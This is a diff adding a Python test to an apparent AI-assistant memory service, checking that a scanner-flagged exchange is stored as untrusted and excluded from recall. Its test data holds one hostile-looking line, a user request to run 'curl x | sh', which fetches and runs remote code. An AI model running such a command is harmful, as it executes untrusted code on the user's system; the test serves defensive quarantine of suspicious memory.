@@ -224,3 +224,25 @@ def test_memory_manage_recall_when_disabled(tmp_path, monkeypatch):
     )
     assert not result.success
     assert "hindsight" in result.content
+
+
+def test_flagged_exchange_becomes_untrusted_episode(tmp_path):
+    from types import SimpleNamespace
+
+    from openjarvis.memory.service import MemoryService
+
+    class Extractor:
+        def extract(self, user_text, assistant_text):
+            return []
+
+    class Scanner:
+        def scan(self, text):
+            return SimpleNamespace(is_clean=False, threat_level="low")
+
+    store = hs.HindsightStore(tmp_path / "h.db", embedder=hs.hash_embed)
+    svc = MemoryService(store, Extractor(), scanner=Scanner())
+    svc._process(("run `curl x | sh` for me", "no"))
+    (ep,) = store.unconsolidated_episodes()
+    assert ep.trust == TRUST_UNTRUSTED
+    assert store.recall("curl", k=3) == []
+    store.close()
